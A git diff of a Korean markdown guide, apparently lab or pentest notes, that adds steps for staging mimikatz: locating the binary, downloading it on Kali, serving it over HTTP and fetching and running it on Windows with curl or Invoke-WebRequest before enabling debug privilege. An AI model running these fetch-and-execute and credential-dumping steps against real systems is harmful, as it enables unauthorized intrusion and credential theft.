@@ -18,16 +18,51 @@ AV/EDR에서 mimikatz.exe를 탐지하는 경우가 많으므로, 메모리 로�
 
 ## 기본 설정
 
-Windows 관리자 PowerShell에서 `mimikatz.exe`가 있는 폴더로 이동해 실행한다. 아래 `privilege::debug`부터는 `mimikatz #` 프롬프트에 입력한다.
+### Windows CMD에서 찾기
+
+```cmd
+where.exe /r C:\Tools mimikatz.exe
+where.exe /r C:\Temp mimikatz.exe
+where.exe /r "%USERPROFILE%\Desktop" mimikatz.exe
+where.exe /r "%USERPROFILE%\Downloads" mimikatz.exe
+```
+
+### Windows PowerShell에서 찾기
 
 ```powershell
-cd C:\Tools\mimikatz\x64   # 예시 경로: 실제 파일 위치로 변경
-.\mimikatz.exe
+$paths = 'C:\Tools', 'C:\Temp', "$env:USERPROFILE\Desktop", "$env:USERPROFILE\Downloads"
+Get-ChildItem -Path $paths -Filter mimikatz.exe -File -Recurse -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName
+```
+`C:\` 전체 검색은 오래 걸릴 수 있으므로 파일을 둘 만한 폴더부터 확인한다. 결과가 없으면 Kali에서 실행 파일을 준비한다.
+
+### Kali에서 다운로드하고 Windows로 전송
+
+```bash
+mkdir -p ~/tools/mimikatz
+cd ~/tools/mimikatz
+wget -O mimikatz_trunk.zip 'https://github.com/gentilkiwi/mimikatz/releases/download/2.2.0-20220919/mimikatz_trunk.zip'
+unzip mimikatz_trunk.zip 'x64/mimikatz.exe'
+cd x64
+python3 -m http.server 8000
+```
+
+cmd에서 다운로드:
+```cmd
+mkdir C:\Temp
+curl.exe --noproxy "*" http://<칼리IP>:8000/mimikatz.exe -o C:\Temp\mimikatz.exe
+dir C:\Temp\mimikatz.exe
+C:\Temp\mimikatz.exe
+```
+powershell에서 다운로드:
+```powershell
+New-Item -ItemType Directory -Path C:\Temp -Force | Out-Null
+Invoke-WebRequest -Uri 'http://<칼리IP>:8000/mimikatz.exe' -OutFile 'C:\Temp\mimikatz.exe' -UseBasicParsing
+& 'C:\Temp\mimikatz.exe'
 ```
 
 ```bash
-# mimikatz # 프롬프트
-privilege::debug
+# 권환 활성화
+privilege::debug 
 # -> Privilege '20' OK  (성공)
 # -> ERROR kuhl_m_privilege_simple ; RtlAdjustPrivilege (20) c0000061 (실패 -> 관리자 권한 부족)
 
